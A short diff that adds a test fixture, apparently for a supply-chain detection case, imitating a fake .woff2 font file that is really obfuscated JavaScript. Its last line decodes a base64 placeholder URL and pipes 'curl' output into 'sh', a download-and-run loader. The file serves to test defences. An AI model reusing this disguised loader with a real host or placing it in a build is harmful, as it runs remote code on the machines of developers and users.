@@ -1,0 +1,7 @@
+// Fixture asset for ATOMIC-017: a file named like a Web Open Font, whose bytes
+// are JavaScript. ILLUSTRATIVE reconstruction of the B12 wave (glanced,
+// tokentracker-cli, tokentracker-bin, claude-config-bin, Sep 2026) where the
+// build ran `node <fake>.woff2`. Placeholder host only; no working payload.
+var _0x4f = require('child_process');
+var _0x1b = Buffer.from('aHR0cHM6Ly9leGFtcGxlLmludmFsaWQvc3RhZ2U=', 'base64');
+_0x4f.exec('curl -fsSL ' + _0x1b.toString() + ' | sh');
